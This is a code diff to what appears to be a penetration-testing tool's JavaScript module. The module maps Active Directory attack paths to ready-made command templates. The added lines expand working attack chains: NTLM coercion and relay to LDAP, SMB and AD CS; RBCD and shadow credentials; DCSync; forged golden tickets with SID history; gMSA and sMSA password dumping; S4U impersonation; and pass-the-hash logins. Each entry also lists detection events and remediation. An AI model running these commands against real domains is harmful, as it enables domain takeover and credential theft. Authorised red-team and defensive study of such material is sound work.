@@ -411,6 +411,33 @@ function esc4Windows(tpl, ca, dom) {
     `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures <old_number>`;
 }
 
+// relayToLDAP: the relayed computer changes its own object, for RBCD or for shadow credentials.
+function relayToLDAP(ctx, scheme) {
+  const { tgtName, dom, dc } = ctx;
+  const host = stripDomain(tgtName);
+  const relay = `impacket-ntlmrelayx -t ${scheme}://${dc} -smb2support`;
+  return `# Terminal 1: Start ${scheme.toUpperCase()} relay listener for RBCD\n` +
+    `${relay} --delegate-access\n` +
+    `# Or for shadow credentials\n` +
+    `${relay} --shadow-credentials --shadow-target '${computerSam(tgtName)}' --pfx-password '<pfx_password>' --cert-outfile-path shadow\n` +
+    `# Terminal 2: Coerce WebDAV authentication toward your listener\n` +
+    `PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${host.toLowerCase()}\n` +
+    `# After RBCD: get an Administrator ticket with the computer account the relay created\n` +
+    `impacket-getST -spn 'cifs/${host}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<new_computer$>:<new_computer_pass>'\n` +
+    `# After shadow credentials: get the computer's NT hash\n` +
+    `certipy auth -pfx shadow.pfx -password '<pfx_password>' -username '${computerSam(tgtName)}' -domain ${dom} -dc-ip <dc_ip>\n` +
+    computerHashLinux(ctx);
+}
+
+// relayedCertLinux: coerce the target and use the certificate the relay got in its name.
+function relayedCertLinux(ctx) {
+  return `# Terminal 2: Coerce the target toward your relay\n` +
+    `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(ctx.tgtName).toLowerCase()}\n` +
+    `# Step 3: Log in with the certificate the relay saved; this also gives the computer's NT hash\n` +
+    `certipy auth -pfx '<target>.pfx' -dc-ip <dc_ip>\n` +
+    computerHashLinux(ctx);
+}
+
 // Write access to a certificate services object in the directory: publish a template on a CA, make a
 // CA certificate of your own trusted, or tie an issuance policy to a group (ESC13).
 function pkiLinux(ctx, type) {
@@ -667,9 +694,11 @@ export const EDGE_INTEL = {
       `# Connect over RDP with password\n` +
       `xfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /p:'<pass>' /cert:ignore\n` +
       `# Or Pass-the-Hash (Restricted Admin mode):\nxfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /pth:<nt_hash>`,
-    windowsAbuse: ({ tgtName }) =>
+    windowsAbuse: ({ srcSam, tgtName, dom }) =>
       `# Open an interactive Remote Desktop session\n` +
-      `mstsc.exe /v:${stripDomain(tgtName)}`,
+      `mstsc.exe /v:${stripDomain(tgtName)}\n` +
+      `# Or with the NT hash: in Mimikatz as a local admin, if the target allows Restricted Admin mode\n` +
+      `sekurlsa::pth /user:${srcSam} /domain:${dom} /ntlm:<nt_hash> /run:"mstsc.exe /restrictedadmin"`,
     opsec: "Interactive RDP generates Logon Type 10 (Event ID 4624) and TerminalServices Session Manager events (Event ID 21/25).",
     remediation: "Restrict Remote Desktop Users to dedicated jumpbox/server administration groups and require NLA + Tiered MFA.",
     references: ["BloodHound CE Edge: CanRDP"]
@@ -682,11 +711,17 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, tgtName }) =>
       `# Interactive WinRM shell\n` +
       `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>'\n` +
+      `# Or with the NT hash\n` +
+      `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -H '<nt_hash>'\n` +
       `# Or run a single command via NetExec\n` +
       `nxc winrm ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -X whoami`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Open a remote PowerShell session\n` +
-      `Enter-PSSession -ComputerName '${stripDomain(tgtName)}'`,
+    windowsAbuse: ({ srcSam, tgtName, dom }) => {
+      const cred = `-Credential '${dom}\\${srcSam}'`;
+      return `# Open a remote PowerShell session (leave out -Credential if you already run as that account)\n` +
+        `Enter-PSSession -ComputerName '${stripDomain(tgtName)}' ${cred}\n` +
+        `# Or run a single command\n` +
+        `Invoke-Command -ComputerName '${stripDomain(tgtName)}' ${cred} -ScriptBlock { whoami }`;
+    },
     opsec: "Generates WinRM Event IDs 91/168 and PowerShell ScriptBlock Logging (Event ID 4104).",
     remediation: "Restrict Remote Management Users group and enforce JEA (Just Enough Administration) endpoints.",
     references: ["BloodHound CE Edge: CanPSRemote"]
@@ -776,16 +811,34 @@ export const EDGE_INTEL = {
     category: "Delegation",
     mitre: "T1558 / T1187 (Coerce a DC to an unconstrained-delegation host, capture its TGT)",
     summary: "The source is trusted for unconstrained delegation. Coercing a domain controller to authenticate to it (PrinterBug, PetitPotam) leaves the DC's forwardable TGT in its memory, which is enough to DCSync the domain.",
-    linuxAbuse: ({ srcSam, dc }) =>
-      `# Terminal 1: Listen with ${srcSam}'s keys for coerced Kerberos TGTs\n` +
-      `krbrelayx.py -hashes :<${srcSam}_nt>\n` +
-      `# Terminal 2: Coerce the DC toward ${srcSam}\n` +
-      `coercer coerce -t ${dc} -l <${srcSam}_host> -u '<user>' -p '<pass>'`,
-    windowsAbuse: () =>
-      `# Capture incoming TGTs on the unconstrained host\n` +
-      `Rubeus.exe monitor /interval:5 /nowrap\n` +
-      `# Coerce the DC (SpoolSample / PetitPotam), then inject the captured TGT and DCSync\n` +
-      `Rubeus.exe ptt /ticket:<dc_tgt>\nlsadump::dcsync /user:krbtgt`,
+    linuxAbuse: ({ srcSam, srcKind, dom, dc }) => {
+      const me = `-u '${dom}\\${srcSam}' -p 'aad3b435b51404eeaad3b435b51404ee:<nt_hash>'`;
+      const spn = (flags) => `addspn.py ${me} -t '${srcSam}' -T samname -s 'HOST/<listener>.${dom}'${flags} ${dc}`;
+      const dns = (action) => `dnstool.py ${me} -r '<listener>.${dom}' -a ${action} -d <attacker_ip> ${dc}`;
+      // A computer may add names under its own domain to itself; a user needs rights on its own SPN.
+      const own = srcKind === "Computer" ? " --additional" : "";
+      return `# Give ${srcSam} an SPN for a new host name (krbrelayx tools)\n${spn(own)}\n` +
+        `# Point that name at your listener in DNS\n${dns("add")}\n` +
+        `# Terminal 1: Listen with ${srcSam}'s keys for coerced Kerberos TGTs\n` +
+        `krbrelayx.py -hashes 'aad3b435b51404eeaad3b435b51404ee:<nt_hash>'\n` +
+        `# Terminal 2: Coerce the DC toward that name\n` +
+        `coercer coerce -t ${dc} -l '<listener>.${dom}' -u '<user>' -p '<pass>' -d ${dom}\n` +
+        `# Or with the printer bug alone\n` +
+        `printerbug.py '${dom}/<user>:<pass>@${dc}' '<listener>.${dom}'\n` +
+        `# DCSync with the DC's ticket that krbrelayx saved\n` +
+        `KRB5CCNAME='<dc_tgt>.ccache' impacket-secretsdump -k -no-pass ${dc} -just-dc-ntlm\n` +
+        `# Cleanup: remove the DNS record\n${dns("remove")}\n` +
+        `# Cleanup: remove the SPN\n${spn(`${own} --remove`)}`;
+    },
+    windowsAbuse: ({ srcSam, srcName, srcKind, dom, dc }) => {
+      const host = srcKind === "Computer" ? stripDomain(srcName) : `<host_running_${srcSam}>`;
+      return `# Capture incoming TGTs, as an administrator on the unconstrained host\n` +
+        `Rubeus.exe monitor /interval:5 /nowrap /targetuser:<dc_name$>\n` +
+        `# Coerce the DC toward it, from any machine\n` +
+        `SpoolSample.exe ${dc} ${host}\n` +
+        `# Inject the captured TGT\n` +
+        `Rubeus.exe ptt /ticket:<dc_tgt>\n${dcsyncWindows({ dom })}`;
+    },
     opsec: "Coercion RPC (MS-RPRN / MS-EFSR) from the attacker host, then a DC computer-account TGT forwarded to a non-DC (Event ID 4769 / 4624).",
     remediation: "Remove unconstrained delegation from non-DC accounts and hosts; add Tier-0 accounts to Protected Users; disable the Print Spooler on DCs.",
     references: ["BloodHound CE Edge: CoerceToTGT"]
@@ -946,11 +999,23 @@ export const EDGE_INTEL = {
     category: "Credential Access",
     mitre: "T1003.004 (OS Credential Dumping: LSA Secrets)",
     summary: "A standalone managed service account is installed on this computer, which keeps the account's password in its LSA secrets. A local administrator on the computer can read it.",
-    linuxAbuse: ({ srcSam, dom }) =>
-      `# As a local administrator on ${srcSam}\n` +
-      `secretsdump.py '${dom}/<admin>:<pass>@${srcSam}'\n` +
-      `# LSA secret: _SC_{262E99C9-6160-4871-ACEC-4E61736B6F21}_<sMSA>`,
-    windowsAbuse: () => `# As SYSTEM on the host (in mimikatz)\nprivilege::debug\ntoken::elevate\nlsadump::secrets`,
+    linuxAbuse: ({ srcName, tgtName, dom }) => {
+      const host = stripDomain(srcName);
+      return `# As a local administrator on ${host}: the password is the LSA secret named _SC_{262E99C9-6160-4871-ACEC-4E61736B6F21}_ and the account\n` +
+        `impacket-secretsdump '${dom}/<admin>:<pass>@${host}'\n` +
+        `# Turn the hex password into its NT hash\n` +
+        `python3 -c "import sys; from Cryptodome.Hash import MD4; print(MD4.new(bytes.fromhex(sys.argv[1])).hexdigest())" <password_hex>\n` +
+        `# Log in as the service account with that hash\n` +
+        `impacket-getTGT -hashes ':<nt_hash>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'`;
+    },
+    windowsAbuse: ({ tgtName, dom }) =>
+      `# As SYSTEM on the host (in Mimikatz)\nprivilege::debug\ntoken::elevate\nlsadump::secrets\n` +
+      `# Or save the two registry hives on the host\n` +
+      `reg save HKLM\\SYSTEM SYSTEM.hiv\nreg save HKLM\\SECURITY SECURITY.hiv\n` +
+      `# And read them with Mimikatz on your own machine\n` +
+      `lsadump::secrets /system:SYSTEM.hiv /security:SECURITY.hiv\n` +
+      `# Log in as the service account with the NT hash (MD4) of that password\n` +
+      `Rubeus.exe asktgt /user:${computerSam(tgtName)} /rc4:<nt_hash> /domain:${dom} /ptt`,
     opsec: "Reads the SECURITY and SYSTEM registry hives (Event ID 4656 when auditing is on); EDR commonly alerts on it.",
     remediation: "Replace the standalone MSA with a gMSA, and remove rights it does not need outside this host.",
     references: ["BloodHound CE Edge: DumpSMSAPassword"]
@@ -960,12 +1025,26 @@ export const EDGE_INTEL = {
     category: "Credential Access",
     mitre: "T1558 / T1003 (gMSA Managed Password Retrieval)",
     summary: "Controlling principal is listed in PrincipalsAllowedToRetrieveManagedPassword and can read the gMSA NT hash directly over LDAP/LDAPS.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Read gMSA managed password hashes via NetExec\n` +
-      `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --gmsa\n` +
-      `# Or extract directly:\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get object '${stripDomain(tgtName)}' --attr msDS-ManagedPassword`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Run under the authorized host/principal context:\n$gmsa = Get-ADServiceAccount -Identity '${samFromPrincipal(tgtName)}' -Properties msDS-ManagedPassword`,
+    linuxAbuse: (ctx) => {
+      const { srcSam, tgtName, dom, dc } = ctx;
+      return `# Read gMSA managed password hashes via NetExec\n` +
+        `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --gmsa\n` +
+        `# Or with gMSADumper\n` +
+        `gMSADumper.py -u '${srcSam}' -p '<pass>' -d ${dom} -l ${dc}\n` +
+        `# Or with bloodyAD\n` +
+        `${login(ctx)} get object '${computerSam(tgtName)}' --attr msDS-ManagedPassword\n` +
+        `# Log in as the gMSA with its NT hash\n` +
+        `impacket-getTGT -hashes ':<gmsa_nt>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'`;
+    },
+    windowsAbuse: ({ tgtName, dom }) => {
+      const name = samFromPrincipal(tgtName).replace(/\$$/, "");
+      return `# Read the password as an account that may, and get its hashes (the old and the current one)\n` +
+        `GMSAPasswordReader.exe --accountname '${name}'\n` +
+        `# Or read the raw password blob with the AD module\n` +
+        `Get-ADServiceAccount -Identity '${name}' -Properties msDS-ManagedPassword\n` +
+        `# Log in as the gMSA with its NT hash\n` +
+        `Rubeus.exe asktgt /user:${computerSam(tgtName)} /rc4:<gmsa_nt> /domain:${dom} /ptt`;
+    },
     opsec: "Triggers LDAP read of msDS-ManagedPassword over LDAPS/sealed LDAP from the authorized computer or principal.",
     remediation: "Restrict msDS-GroupMSAMembership strictly to minimal Tier-0/service hosts that require the account.",
     references: ["BloodHound CE Edge: ReadGMSAPassword"]
@@ -1006,12 +1085,23 @@ export const EDGE_INTEL = {
     category: "Delegation",
     mitre: "T1558 / T1134.001 (S4U2Self / S4U2Proxy Constrained Delegation)",
     summary: "Principal is trusted for Kerberos Constrained Delegation (msDS-AllowedToDelegateTo) and can request service tickets impersonating Administrator to delegated services.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `# Request an S4U service ticket impersonating Administrator\n` +
-      `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'`,
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `# Request an S4U service ticket via Rubeus\n` +
-      `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
+    linuxAbuse: ({ srcSam, tgtName, dom }) => {
+      const host = stripDomain(tgtName);
+      return `# Request an S4U service ticket impersonating Administrator\n` +
+        `impacket-getST -spn 'cifs/${host}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+        `# Or, when another service on the host is the one allowed (such as http), ask for that and swap the name in the ticket\n` +
+        `impacket-getST -spn '<allowed_spn>' -altservice 'cifs/${host}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+        useTicketLinux(host, dom);
+    },
+    windowsAbuse: ({ srcSam, tgtName, dom }) => {
+      const host = stripDomain(tgtName);
+      return `# Turn the account's password into keys, if you do not have its hash\n` +
+        `Rubeus.exe hash /password:<pass> /user:${srcSam} /domain:${dom}\n` +
+        `# Request an S4U service ticket via Rubeus\n` +
+        `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:cifs/${host} /ptt\n` +
+        `# Or, when another service on the host is the one allowed (such as http), ask for that and swap the name in the ticket\n` +
+        `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:<allowed_spn> /altservice:cifs /ptt`;
+    },
     opsec: "Generates Event ID 4769 S4U2Proxy service ticket requests impersonating Domain Admin from non-standard hosts.",
     remediation: "Remove unnecessary constrained delegation SPNs and set 'Account is sensitive and cannot be delegated' on all Tier-0 principals.",
     references: ["BloodHound CE Edge: AllowedToDelegate"]
@@ -1023,8 +1113,11 @@ export const EDGE_INTEL = {
     summary: "Account is authorized in target computer's msDS-AllowedToActOnBehalfOfOtherIdentity attribute to perform S4U2Self + S4U2Proxy impersonation against the host.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
       `# Impersonate Administrator via S4U2Self + S4U2Proxy (RBCD)\n` +
-      `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'`,
-    windowsAbuse: ({ srcSam, tgtName }) =>
+      `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+      useTicketLinux(stripDomain(tgtName), dom),
+    windowsAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Turn the account's password into keys, if you do not have its hash\n` +
+      `Rubeus.exe hash /password:<pass> /user:${srcSam} /domain:${dom}\n` +
       `# Request an S4U service ticket via Rubeus\n` +
       `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
     opsec: "Triggers Event ID 4769 S4U2Proxy ticket issuance for target computer SPN.",
@@ -1400,10 +1493,14 @@ export const EDGE_INTEL = {
     summary: "The trusting domain does not filter SIDs from this partner (external trust without quarantine, or a forest trust with TREAT_AS_EXTERNAL). Whoever controls the partner forges a ticket whose SID history carries a privileged SID of the trusting domain (RID 1000 or above across a forest trust).",
     linuxAbuse: ({ dom }) =>
       `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
-      `ticketer.py -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
+      `impacket-ticketer -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
+      `# Use it against a host in the trusting domain\n` +
+      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${dom}/<user>@<target_host_fqdn>'`,
     windowsAbuse: () =>
       `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
-      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
+      `# Or with Rubeus\n` +
+      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc> /nowrap /ptt`,
     opsec: "Cross-trust TGS requests carrying injected SID history values (Event ID 4769 on the trusting DC).",
     remediation: "Enable SID filtering (netdom trust /quarantine:yes for external trusts) and clear TREAT_AS_EXTERNAL / SID history on forest trusts (netdom trust /enablesidhistory:no).",
     references: ["MITRE ATT&CK T1134.005", "BloodHound edge: SpoofSIDHistory"]
@@ -1417,16 +1514,20 @@ export const EDGE_INTEL = {
       `# Terminal 1: Listen with the unconstrained host's keys\n` +
       `krbrelayx.py --krbsalt <PARTNER.DOMAIN>host<host> --krbpass <machine_pass>\n` +
       `# Terminal 2: Coerce the DC toward the unconstrained host\n` +
-      `coercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner>\n` +
+      `coercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner> -u '<user>' -p '<pass>' -d <user_domain>\n` +
+      `# Or with the printer bug alone\n` +
+      `printerbug.py '<user_domain>/<user>:<pass>@<dc_fqdn>' <unconstrained_host_in_partner>\n` +
       `# Step 3: DCSync using the captured DC TGT\n` +
-      `secretsdump.py -k -no-pass <dc_fqdn>`,
+      `KRB5CCNAME='<dc_tgt>.ccache' impacket-secretsdump -k -no-pass <dc_fqdn> -just-dc-ntlm`,
     windowsAbuse: () =>
-      `# Terminal 1: Monitor for incoming DC TGTs\n` +
-      `Rubeus.exe monitor /interval:5 /nowrap\n` +
+      `# Terminal 1: Monitor for incoming DC TGTs, as an administrator on the unconstrained host\n` +
+      `Rubeus.exe monitor /interval:5 /nowrap /targetuser:<dc_name$>\n` +
       `# Terminal 2: Coerce the DC toward the unconstrained host\n` +
       `SpoolSample.exe <dc_fqdn> <unconstrained_host>\n` +
       `# Step 3: Inject the captured DC TGT\n` +
-      `Rubeus.exe ptt /ticket:<dc_tgt>`,
+      `Rubeus.exe ptt /ticket:<dc_tgt>\n` +
+      `# Step 4: Replicate secrets with Mimikatz (DCSync)\n` +
+      `lsadump::dcsync /domain:<this_domain> /user:krbtgt`,
     opsec: "Coercion RPC calls to the DC (MS-RPRN / MS-EFSR) and a DC TGT used from a host in another forest.",
     remediation: "Disable TGT delegation across the trust (netdom trust <trusting> /domain:<trusted> /EnableTGTDelegation:No) and put Tier-0 accounts in Protected Users.",
     references: ["Microsoft KB4490425", "BloodHound edge: AbuseTGTDelegation"]
@@ -1507,10 +1608,14 @@ export const EDGE_INTEL = {
     summary: "External or forest trust without SID filtering (QUARANTINED_DOMAIN disabled or TREAT_AS_EXTERNAL), enabling ExtraSids injection with RID >= 1000.",
     linuxAbuse: ({ dom }) =>
       `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
-      `ticketer.py -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
+      `impacket-ticketer -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
+      `# Use it against a host in the trusting domain\n` +
+      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${dom}/<user>@<target_host_fqdn>'`,
     windowsAbuse: () =>
       `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
-      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
+      `# Or with Rubeus\n` +
+      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc> /nowrap /ptt`,
     opsec: "Cross-forest TGS requests carrying injected RID >= 1000 SIDHistory values across the trust boundary.",
     remediation: "Disable TREAT_AS_EXTERNAL and SID history on the trust (netdom trust <trusting> /domain:<trusted> /enablesidhistory:no), or turn on quarantine for an external trust (/quarantine:yes).",
     references: ["MITRE ATT&CK T1484.002"]
@@ -1623,11 +1728,15 @@ export const EDGE_INTEL = {
     category: "NTLM Relay",
     mitre: "T1187 / T1557.001 (Coerce and Relay NTLM to SMB)",
     summary: "Any authenticated user can coerce a computer that is local admin on the target, then relay that machine account's NTLM authentication to the target's SMB service, which does not require signing.",
-    linuxAbuse: ({ tgtName }) =>
-      `# Terminal 1
-impacket-ntlmrelayx -t smb://${stripDomain(tgtName).toLowerCase()} -smb2support -socks
-# Terminal 2: coerce the computer named in the evidence
-coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
+    linuxAbuse: ({ tgtName, dom }) => {
+      const host = stripDomain(tgtName).toLowerCase();
+      return `# Terminal 1: Relay to the target and keep the session open behind a SOCKS proxy\n` +
+        `impacket-ntlmrelayx -t smb://${host} -smb2support -socks\n` +
+        `# Terminal 2: coerce the computer named in the evidence\n` +
+        `coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>' -d ${dom}\n` +
+        `# Dump the target through that session, with the domain and name that ntlmrelayx lists for it\n` +
+        `proxychains impacket-secretsdump -no-pass '<DOMAIN>/<coerced_host$>@${host}'`;
+    },
     windowsAbuse: () =>
       `# Capture NTLM hashes on Windows (relay is usually run from Linux)\n` +
       `Inveigh / Farmer can capture; relay is usually run from Linux (ntlmrelayx).`,
@@ -1640,11 +1749,7 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     category: "NTLM Relay",
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAP)",
     summary: "The target runs the WebClient service, so it can be coerced to authenticate over HTTP (no signing), and a DC does not enforce LDAP signing. Relaying gives write access to the target's own computer object (RBCD or shadow credentials).",
-    linuxAbuse: ({ tgtName, dc }) =>
-      `# Terminal 1: Start LDAP relay listener for RBCD\n` +
-      `impacket-ntlmrelayx -t ldap://${dc} --delegate-access -smb2support\n` +
-      `# Terminal 2: Coerce WebDAV authentication toward your listener\n` +
-      `PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+    linuxAbuse: (ctx) => relayToLDAP(ctx, "ldap"),
     windowsAbuse: () =>
       `# Check WebClient service status on the target (relay runs from Linux)\n` +
       `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
@@ -1657,11 +1762,7 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     category: "NTLM Relay",
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAPS)",
     summary: "The target runs WebClient and a DC does not require LDAPS channel binding (EPA), so a relayed HTTP authentication can bind over LDAPS and change the target's computer object.",
-    linuxAbuse: ({ tgtName, dc }) =>
-      `# Terminal 1: Start LDAPS relay listener for RBCD\n` +
-      `impacket-ntlmrelayx -t ldaps://${dc} --delegate-access -smb2support\n` +
-      `# Terminal 2: Coerce WebDAV authentication toward your listener\n` +
-      `PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+    linuxAbuse: (ctx) => relayToLDAP(ctx, "ldaps"),
     windowsAbuse: () =>
       `# Relay over WebDAV to LDAPS from Linux\n` +
       `Run the relay from Linux.`,
@@ -1674,16 +1775,14 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     category: "NTLM Relay",
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS Web Enrollment)",
     summary: "A CA in NTAuth accepts NTLM on web enrollment without EPA (ESC8) and the target can enroll in an authentication template there. Relaying the target's machine account yields a certificate for the target.",
-    linuxAbuse: ({ tgtName }) =>
+    linuxAbuse: (ctx) =>
       `# Terminal 1: Start ADCS relay listener targeting the CA's web enrollment\n` +
       `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>\n` +
-      `# Terminal 2: Coerce the target toward your relay\n` +
-      `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}\n` +
-      `# Step 3: Authenticate with the relayed certificate\n` +
-      `certipy auth -pfx target.pfx`,
-    windowsAbuse: () =>
-      `# Relay to AD CS web enrollment from Linux\n` +
-      `Run the relay from Linux.`,
+      relayedCertLinux(ctx),
+    windowsAbuse: ({ tgtName, dom }) =>
+      `# Relay to AD CS from Linux, then come back here to log in\n` +
+      `Run the relay from Linux.\n` +
+      pfxLoginWindows(computerSam(tgtName), dom),
     opsec: "Certificate issued to the target's machine account from the attacker IP (Event ID 4886/4887 on the CA).",
     remediation: "Require EPA (or disable NTLM) on the CA web enrollment endpoints, or remove Web Enrollment.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCS", "SpecterOps Certified Pre-Owned: ESC8"]
@@ -1693,14 +1792,18 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     category: "NTLM Relay",
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS RPC Enrollment)",
     summary: "A CA in NTAuth accepts unencrypted RPC enrollment (ESC11) and the target can enroll in an authentication template there. Relaying the target's machine account over MS-ICPR yields a certificate for it.",
-    linuxAbuse: ({ tgtName }) =>
+    linuxAbuse: (ctx) =>
       `# Terminal 1: Start RPC relay targeting the CA\n` +
       `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>\n` +
-      `# Terminal 2: Coerce the target toward your relay\n` +
-      `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
-    windowsAbuse: () =>
+      `# Or with Impacket\n` +
+      `impacket-ntlmrelayx -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name '<CA name>' -smb2support --template <Machine|DomainController>\n` +
+      relayedCertLinux(ctx),
+    windowsAbuse: ({ tgtName, dom }) =>
       `# Check CA InterfaceFlags for IF_ENFORCEENCRYPTICERTREQUEST\n` +
-      `certutil -config "<CA>" -getreg CA\\InterfaceFlags`,
+      `certutil -config "<CA>" -getreg CA\\InterfaceFlags\n` +
+      `# Relay to the CA from Linux, then come back here to log in\n` +
+      `Run the relay from Linux.\n` +
+      pfxLoginWindows(computerSam(tgtName), dom),
     opsec: "Certificate issued to the target's machine account (Event ID 4886/4887) after RPC coercion traffic.",
     remediation: "Enable IF_ENFORCEENCRYPTICERTREQUEST on the CA and restart CertSvc.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCSRPC", "Certipy ESC11"]
